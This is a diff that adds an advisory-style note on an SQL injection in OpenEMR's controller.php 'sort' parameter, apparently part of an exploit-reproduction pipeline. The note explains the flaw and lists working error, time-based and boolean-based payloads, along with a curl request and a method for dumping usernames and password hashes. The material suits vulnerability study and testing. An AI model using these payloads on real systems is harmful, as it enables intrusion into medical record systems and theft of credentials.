@@ -1,0 +1,49 @@
+# CVE-2026-25746 -- OpenEMR SQL Injection (controller.php sort parameter)
+# Source: https://github.com/ChrisSub08/CVE-2026-25746_SqlInjectionVulnerabilityOpenEMR7.0.4
+# Affected: OpenEMR prior to 8.0.0 (repo title references 7.0.4)
+# Class: SQL Injection (CWE-89)
+
+## Summary
+The prescriptions controller builds an ORDER BY clause from the 'sort'
+request parameter and concatenates it into the SQL query. The value passes
+only through add_escape_custom() string escaping, which does not protect an
+ORDER BY context, allowing SQL injection. An authenticated user holding the
+standard patients/rx ACL can reach the sink.
+
+Underlying query (per advisory):
+  SELECT id FROM prescriptions WHERE patient_id = ? ORDER BY <sort-injection>
+
+## Vulnerable request
+Endpoint: /controller.php
+Method:   GET
+Route params: prescription= (controller), list= (action), id=<patient id>
+Injectable param: sort
+
+## Documented payloads
+  Error probe   : sort="
+  Syntax check  : sort=(SELECT 1)
+  Time-based    : sort=(SELECT SLEEP(5))
+  Boolean-based : sort=(SELECT ((ASCII(SUBSTRING(username,1,1)) DIV 128) MOD 2) FROM users LIMIT 1)
+
+## Example request (from the repo PoC, author sample values)
+  curl -b "OpenEMR=<session-hash>" -k \
+    'https://<target>/controller.php?prescription=&list=&id=1&sort="'
+
+## Confirmation
+Error-based: the response contains the string
+  "You have an error in your SQL syntax"
+(together with a Query Error heading). This deterministically proves the
+sort parameter is injected into the SQL statement. Time-based: SLEEP(5)
+yields a ~5s delay. Boolean-based: compares response checksums per bit to
+dump users_secure (username + bcrypt hash).
+
+## Authentication note
+The original repo PoC authenticates by supplying an existing OpenEMR session
+cookie (curl -b OpenEMR=...). The synthesized PoC instead performs the
+standard OpenEMR username/password login (interface/main/main_screen.php) to
+match the AMENDER run_poc.py interface, then sends the documented error-probe
+request and confirms via the SQL-syntax-error marker (read/confirm path only
+-- no data exfiltration implemented).
+
+## Files in upstream repo
+  LICENSE, README.md, exploit.py (blind SQLi dumper -- not reproduced here)
